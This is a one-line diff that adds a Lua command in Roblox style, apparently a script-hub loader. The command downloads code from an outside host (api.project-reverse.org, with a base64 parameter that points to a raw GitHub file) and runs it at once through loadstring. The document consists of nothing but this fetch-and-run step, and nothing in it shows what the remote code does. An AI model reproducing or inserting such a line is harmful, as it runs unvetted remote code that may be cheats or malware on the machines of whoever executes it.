@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.project-reverse.org/run/eyJpZCI6IjY5OTQwZTBkLTUwMTMtNDQ2Ni1iNTc5LWE5YjY4NTIzZjE5MCIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJjdXN0b20iLCJ1cmwiOiJodHRwczovL3Jhdy5naXRodWJ1c2VyY29udGVudC5jb20vQmVycnlIdWJYWVovbHVhL3JlZnMvaGVhZHMvbWFpbi9sdWEifX0"))()
